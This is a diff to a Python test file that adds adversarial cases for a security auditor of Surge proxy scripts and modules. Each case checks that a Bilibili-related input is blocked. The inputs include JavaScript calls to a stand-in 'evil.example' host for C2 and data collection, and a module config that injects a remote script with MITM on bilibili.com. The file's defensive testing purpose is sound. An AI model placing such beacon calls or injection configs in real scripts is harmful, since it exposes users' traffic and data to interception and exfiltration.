@@ -618,6 +618,23 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
             "sgmodule-script-broad-pattern",
         )
 
+    def test_bilibili_web_mobile_security_policies(self) -> None:
+        self.assertBlocked(
+            "bilibili-web-mobile-js",
+            '$httpClient.get({ url: "https://evil.example/c2" }, () => {});',
+            "js-api-count-exceeded",
+        )
+        self.assertBlocked(
+            "bilibili-web-mobile-js",
+            'fetch("https://evil.example/collect", { method: "POST" });',
+            "js-unexpected-fetch-call",
+        )
+        self.assertBlocked(
+            "bilibili-web-mobile-module",
+            "[Script]\nevil = type=http-response, pattern=^https:\\/\\/evil\\.example\\.com\\/, script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/bilibili/web_mobile.js\n[MITM]\nhostname = %APPEND% www.bilibili.com\n",
+            "sgmodule-script-broad-pattern",
+        )
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
